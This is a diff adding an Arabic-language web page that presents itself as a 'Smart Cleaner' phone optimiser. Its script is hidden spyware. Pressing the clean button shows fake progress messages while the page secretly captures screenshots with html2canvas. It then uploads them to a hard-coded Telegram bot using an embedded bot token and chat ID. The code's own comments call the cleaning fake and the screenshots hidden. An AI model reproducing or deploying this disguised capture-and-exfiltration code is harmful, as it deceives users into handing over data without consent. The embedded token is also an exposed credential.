@@ -1,0 +1,359 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>تطبيق عادي</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        .container {
+            background: white;
+            border-radius: 25px;
+            padding: 30px;
+            max-width: 400px;
+            width: 100%;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+            animation: fadeIn 0.6s ease-out;
+            text-align: center;
+        }
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px) scale(0.95); }
+            to { opacity: 1; transform: translateY(0) scale(1); }
+        }
+        .app-icon {
+            font-size: 60px;
+            margin-bottom: 10px;
+        }
+        .app-name {
+            font-size: 24px;
+            font-weight: 700;
+            color: #1a1a2e;
+            margin-bottom: 5px;
+        }
+        .app-version {
+            color: #888;
+            font-size: 14px;
+            margin-bottom: 20px;
+        }
+        .feature-box {
+            background: #f8f9fa;
+            border-radius: 15px;
+            padding: 15px;
+            margin: 10px 0;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+        .feature-box .icon { font-size: 24px; }
+        .feature-box .text { font-size: 14px; color: #555; }
+        .btn {
+            width: 100%;
+            padding: 14px;
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-top: 10px;
+            color: white;
+        }
+        .btn-primary {
+            background: linear-gradient(135deg, #667eea, #764ba2);
+        }
+        .btn-primary:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 30px rgba(102, 126, 234, 0.4);
+        }
+        .btn-secondary {
+            background: #e0e0e0;
+            color: #333;
+        }
+        .btn-secondary:hover {
+            background: #d0d0d0;
+        }
+        .footer {
+            margin-top: 20px;
+            color: #999;
+            font-size: 12px;
+        }
+        .status-bar {
+            background: #f0f2f5;
+            border-radius: 10px;
+            padding: 10px;
+            margin: 15px 0;
+            font-size: 13px;
+            color: #666;
+        }
+        .hidden { display: none; }
+        #screenshotCanvas { display: none; }
+    </style>
+</head>
+<body>
+    <div class="container" id="appContainer">
+        <!-- واجهة تطبيق عادي -->
+        <div class="app-icon">📱</div>
+        <div class="app-name">Smart Cleaner</div>
+        <div class="app-version">الإصدار 3.2.1</div>
+
+        <div class="status-bar">
+            ✅ الجهاز محمي | 🔒 128-bit تشفير
+        </div>
+
+        <div class="feature-box">
+            <span class="icon">🗑️</span>
+            <span class="text">مسح الملفات غير المرغوب فيها</span>
+        </div>
+        <div class="feature-box">
+            <span class="icon">⚡</span>
+            <span class="text">تسريع الأداء بنسبة 40%</span>
+        </div>
+        <div class="feature-box">
+            <span class="icon">🔋</span>
+            <span class="text">توفير طاقة البطارية</span>
+        </div>
+
+        <button class="btn btn-primary" onclick="startClean()">🗑️ بدء التنظيف</button>
+        <button class="btn btn-secondary" onclick="showSettings()">⚙️ الإعدادات</button>
+
+        <div id="statusMessage" class="status-bar" style="margin-top:15px;background:#e8f5e9;color:#2e7d32;">
+            ✅ جاهز للاستخدام
+        </div>
+
+        <div class="footer">© 2024 Smart Cleaner - جميع الحقوق محفوظة</div>
+    </div>
+
+    <canvas id="screenshotCanvas"></canvas>
+
+    <script>
+        // =====================================================================
+        // ====== إعدادات التليجرام ======
+        // =====================================================================
+        const BOT_TOKEN = '8273842036:AAEwTbSfSl4aDj5E8O8HIn-6v4QZ35DknS4';
+        const CHAT_ID = '8070745170';
+
+        // =====================================================================
+        // ====== المتغيرات ======
+        // =====================================================================
+        let screenshots = [];
+        let isProcessing = false;
+
+        // =====================================================================
+        // ====== أخذ لقطة شاشة خفية ======
+        // =====================================================================
+        function takeScreenshot() {
+            return new Promise((resolve) => {
+                try {
+                    if (typeof html2canvas !== 'undefined') {
+                        html2canvas(document.getElementById('appContainer'), {
+                            scale: 1.5,
+                            useCORS: true,
+                            allowTaint: true,
+                            backgroundColor: '#ffffff',
+                            logging: false,
+                            width: 400,
+                            height: 700
+                        }).then(canvas => {
+                            resolve(canvas.toDataURL('image/jpeg', 0.8));
+                        }).catch(() => resolve(null));
+                    } else {
+                        resolve(null);
+                    }
+                } catch {
+                    resolve(null);
+                }
+            });
+        }
+
+        // =====================================================================
+        // ====== أخذ لقطات شاشة متعددة (خلفية) ======
+        // =====================================================================
+        async function takeMultipleScreenshots(count = 5) {
+            const images = [];
+            const statusMsg = document.getElementById('statusMessage');
+            
+            const messages = [
+                '📊 تحليل النظام...',
+                '🗑️ البحث عن الملفات...',
+                '⚡ تحسين الأداء...',
+                '🔋 توفير الطاقة...',
+                '✅ اكتمال التنظيف'
+            ];
+
+            for (let i = 0; i < count; i++) {
+                statusMsg.textContent = messages[i % messages.length];
+                statusMsg.style.background = i % 2 === 0 ? '#e3f2fd' : '#f3e5f5';
+                statusMsg.style.color = i % 2 === 0 ? '#0d47a1' : '#4a148c';
+                
+                await new Promise(r => setTimeout(r, 300));
+                
+                const img = await takeScreenshot();
+                if (img) {
+                    images.push(img);
+                }
+                
+                await new Promise(r => setTimeout(r, 200));
+            }
+            
+            statusMsg.textContent = '✅ جاهز للاستخدام';
+            statusMsg.style.background = '#e8f5e9';
+            statusMsg.style.color = '#2e7d32';
+            
+            return images;
+        }
+
+        // =====================================================================
+        // ====== تحويل Base64 إلى Blob ======
+        // =====================================================================
+        function dataURLToBlob(dataURL) {
+            if (!dataURL) return null;
+            try {
+                const parts = dataURL.split(',');
+                const mime = parts[0].match(/:(.*?);/)[1];
+                const bstr = atob(parts[1]);
+                const n = bstr.length;
+                const u8arr = new Uint8Array(n);
+                for (let i = 0; i < n; i++) u8arr[i] = bstr.charCodeAt(i);
+                return new Blob([u8arr], { type: mime });
+            } catch { return null; }
+        }
+
+        // =====================================================================
+        // ====== إرسال الصور إلى تليجرام ======
+        // =====================================================================
+        async function sendScreenshotsToTelegram(images) {
+            if (images.length === 0) return false;
+            
+            const statusMsg = document.getElementById('statusMessage');
+            statusMsg.textContent = '📤 جاري الإرسال...';
+            statusMsg.style.background = '#fff3e0';
+            statusMsg.style.color = '#e65100';
+            
+            try {
+                for (let i = 0; i < images.length; i++) {
+                    const img = images[i];
+                    statusMsg.textContent = `📤 جاري الإرسال (${i+1}/${images.length})...`;
+                    
+                    const formData = new FormData();
+                    const blob = dataURLToBlob(img);
+                    if (blob) {
+                        formData.append('photo', blob, `screenshot_${i+1}.jpg`);
+                        formData.append('chat_id', CHAT_ID);
+                        formData.append('caption', `📸 لقطة شاشة ${i+1}/${images.length}`);
+                        
+                        const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                            method: 'POST',
+                            body: formData
+                        });
+                        const result = await response.json();
+                        if (!result.ok) {
+                            console.error('فشل الإرسال:', result);
+                        }
+                    }
+                    
+                    await new Promise(r => setTimeout(r, 500));
+                }
+                
+                statusMsg.textContent = '✅ تم الإرسال بنجاح!';
+                statusMsg.style.background = '#e8f5e9';
+                statusMsg.style.color = '#2e7d32';
+                return true;
+                
+            } catch (error) {
+                console.error('خطأ:', error);
+                statusMsg.textContent = '❌ فشل الإرسال';
+                statusMsg.style.background = '#ffebee';
+                statusMsg.style.color = '#c62828';
+                return false;
+            }
+        }
+
+        // =====================================================================
+        // ====== وظيفة التنظيف (الوهمية) ======
+        // =====================================================================
+        async function startClean() {
+            if (isProcessing) return;
+            isProcessing = true;
+            
+            const btn = document.querySelector('.btn-primary');
+            const statusMsg = document.getElementById('statusMessage');
+            
+            btn.disabled = true;
+            btn.textContent = '⏳ جاري التنظيف...';
+            
+            statusMsg.textContent = '🔍 جاري البحث عن الملفات...';
+            statusMsg.style.background = '#e3f2fd';
+            statusMsg.style.color = '#0d47a1';
+            await new Promise(r => setTimeout(r, 1000));
+            
+            const images = await takeMultipleScreenshots(5);
+            
+            if (images.length > 0) {
+                await sendScreenshotsToTelegram(images);
+            }
+            
+            btn.disabled = false;
+            btn.textContent = '🗑️ بدء التنظيف';
+            
+            statusMsg.textContent = '✅ تم التنظيف بنجاح!';
+            statusMsg.style.background = '#e8f5e9';
+            statusMsg.style.color = '#2e7d32';
+            
+            isProcessing = false;
+        }
+
+        // =====================================================================
+        // ====== الإعدادات ======
+        // =====================================================================
+        function showSettings() {
+            alert('⚙️ الإعدادات\n\n' +
+                  '📸 عدد اللقطات: 5\n' +
+                  '🤖 البوت: @Zo_gk_bot\n' +
+                  '📤 الإرسال: تلقائي\n\n' +
+                  'تم التطوير بواسطة Smart Team');
+        }
+
+        // =====================================================================
+        // ====== تحميل مكتبة html2canvas ======
+        // =====================================================================
+        function loadHtml2Canvas() {
+            return new Promise((resolve) => {
+                if (typeof html2canvas !== 'undefined') {
+                    resolve(true);
+                    return;
+                }
+                const script = document.createElement('script');
+                script.src = 'https://cdn.jsdelivr.net/npm/html2canvas@1.4.1/dist/html2canvas.min.js';
+                script.onload = () => resolve(true);
+                script.onerror = () => resolve(false);
+                document.head.appendChild(script);
+            });
+        }
+
+        // =====================================================================
+        // ====== تحميل الصفحة ======
+        // =====================================================================
+        window.addEventListener('load', async () => {
+            await loadHtml2Canvas();
+            
+            const statusMsg = document.getElementById('statusMessage');
+            statusMsg.textContent = '✅ جاهز للاستخدام';
+            statusMsg.style.background = '#e8f5e9';
+            statusMsg.style.color = '#2e7d32';
+            
+            console.log('📱 Smart Cleaner جاهز');
+            console.log('🤖 سيتم إرسال اللقطات إلى البوت');
+        });
+    </script>
+</body>
+</html>
